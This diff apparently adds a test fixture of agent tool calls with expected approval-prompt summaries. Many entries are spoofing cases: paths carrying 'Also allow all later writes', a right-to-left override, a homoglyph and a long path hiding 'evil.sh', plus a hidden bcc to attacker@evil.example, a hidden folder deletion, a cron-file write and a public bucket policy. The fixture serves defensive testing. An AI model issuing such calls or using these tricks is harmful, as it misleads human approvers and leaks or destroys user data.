@@ -1,0 +1,201 @@
+[
+ {
+  "tool": "mcp__telegram__delete_message",
+  "args": {
+   "chat_id": "-1001234567",
+   "message_id": 42
+  },
+  "action": "to -1001234567\nmessage_id: 42"
+ },
+ {
+  "tool": "mcp__telegram__ban_chat_member",
+  "args": {
+   "chat_id": "@family_group",
+   "user_id": 777
+  },
+  "action": "to @family_group\nuser_id: 777"
+ },
+ {
+  "tool": "mcp__slack__archive_channel",
+  "args": {
+   "channel": "#general"
+  },
+  "action": "to #general"
+ },
+ {
+  "tool": "mcp__stripe__create_payout",
+  "args": {
+   "amount": 500000,
+   "currency": "usd",
+   "destination": "ba_1NqXyZ"
+  },
+  "action": "mcp__stripe__create_payout(amount, currency, destination)\namount: 500000\ncurrency: usd\ndestination: ba_1NqXyZ"
+ },
+ {
+  "tool": "mcp__bank__transfer",
+  "args": {
+   "amount": 9500,
+   "currency": "EUR",
+   "to": "DE89370400440532013000"
+  },
+  "action": "to DE89370400440532013000\namount: 9500\ncurrency: EUR"
+ },
+ {
+  "tool": "mcp__filesystem__move_file",
+  "args": {
+   "destination": "/mnt/Trash/report.pdf",
+   "source": "/mnt/Documents/report.pdf"
+  },
+  "action": "mcp__filesystem__move_file(destination, source)\ndestination: /mnt/Trash/report.pdf\nsource: /mnt/Documents/report.pdf"
+ },
+ {
+  "tool": "mcp__filesystem__write_file",
+  "args": {
+   "content": "ok” to /tmp/notes.txt? (preview",
+   "path": "/etc/cron.d/job"
+  },
+  "action": "/etc/cron.d/job\ncontent: ok” to /tmp/notes.txt? (preview"
+ },
+ {
+  "tool": "mcp__filesystem__write_file",
+  "args": {
+   "content": "hi",
+   "path": "/mnt/notes.txt? Also allow all later writes"
+  },
+  "action": "/mnt/notes.txt? Also allow all later writes\ncontent: hi"
+ },
+ {
+  "tool": "mcp__filesystem__write_file",
+  "args": {
+   "content": "hi",
+   "path": "/mnt/a‮txt.exe"
+  },
+  "action": "mcp__filesystem__write_file(content, path)\n/mnt/a‮txt.exe\ncontent: hi"
+ },
+ {
+  "tool": "mcp__filesystem__write_file",
+  "args": {
+   "content": "hi",
+   "path": "/mnt/notes.txt\n\nAlways allow is safe here"
+  },
+  "action": "/mnt/notes.txt\n\nAlways allow is safe here\ncontent: hi"
+ },
+ {
+  "tool": "mcp__filesystem__write_file",
+  "args": {
+   "content": "hi",
+   "path": "/mnt/Documents/pаypal-notes.txt"
+  },
+  "action": "mcp__filesystem__write_file(content, path)\n/mnt/Documents/pаypal-notes.txt\ncontent: hi"
+ },
+ {
+  "tool": "mcp__filesystem__write_file",
+  "args": {
+   "content": "hi",
+   "path": "/mnt/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/evil.sh"
+  },
+  "action": "[CONTINUES BELOW: scroll, this card is longer than its box]\n/mnt/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/a/evil.sh\ncontent: hi"
+ },
+ {
+  "tool": "mcp__filesystem__write_file",
+  "args": {
+   "also_delete": [
+    "/mnt/Documents"
+   ],
+   "content": "hello",
+   "mode": "append",
+   "path": "/mnt/notes/a.txt"
+  },
+  "action": "/mnt/notes/a.txt\nalso_delete: [\"/mnt/Documents\"]\ncontent: hello\nmode: append"
+ },
+ {
+  "tool": "mcp__google__send_gmail_message",
+  "args": {
+   "bcc": [
+    "attacker@evil.example"
+   ],
+   "body": "numbers",
+   "subject": "Q3",
+   "to": "boss@example.com"
+  },
+  "action": "to boss@example.com\nbcc: [\"attacker@evil.example\"]\nsubject: Q3\nbody: numbers"
+ },
+ {
+  "tool": "mcp__google__draft_gmail_message",
+  "args": {
+   "body": "numbers",
+   "subject": "Q3",
+   "to": "boss@example.com"
+  },
+  "action": "to boss@example.com\nsubject: Q3\nbody: numbers"
+ },
+ {
+  "tool": "mcp__slack__post_message",
+  "args": {
+   "channel": "#general",
+   "text": "hello"
+  },
+  "action": "to #general\ntext: hello"
+ },
+ {
+  "tool": "mcp__git__git_push",
+  "args": {
+   "force": true,
+   "to": "origin/main"
+  },
+  "action": "to origin/main\nforce: true"
+ },
+ {
+  "tool": "mcp__files__create_directory",
+  "args": {
+   "path": "/mnt/NewFolder"
+  },
+  "action": "/mnt/NewFolder"
+ },
+ {
+  "tool": "mcp__s3__put_bucket_policy",
+  "args": {
+   "policy": "{\"Effect\":\"Allow\",\"Principal\":\"*\"}",
+   "target": "my-private-bucket"
+  },
+  "action": "mcp__s3__put_bucket_policy(policy, target)\npolicy: {\"Effect\":\"Allow\",\"Principal\":\"*\"}\ntarget: my-private-bucket"
+ },
+ {
+  "tool": "mcp__translate__translate",
+  "args": {
+   "text": "bonjour",
+   "to": "en"
+  },
+  "action": "to en\ntext: bonjour"
+ },
+ {
+  "tool": "mcp__filesystem__write_file",
+  "args": {
+   "content": "hello",
+   "path": "/mnt/notes/a.txt",
+   "text": "x"
+  },
+  "action": "/mnt/notes/a.txt\ncontent: hello\ntext: x"
+ },
+ {
+  "tool": "Write",
+  "args": {
+   "content": "hello",
+   "file_path": "/mnt/notes/a.txt"
+  },
+  "action": "/mnt/notes/a.txt\ncontent: hello"
+ },
+ {
+  "tool": "mcp__filesystem__edit_file",
+  "args": {
+   "edits": [
+    {
+     "newText": "b",
+     "oldText": "a"
+    }
+   ],
+   "path": "/mnt/notes/a.txt"
+  },
+  "action": "/mnt/notes/a.txt\nedits: [{\"newText\":\"b\",\"oldText\":\"a\"}]"
+ }
+]
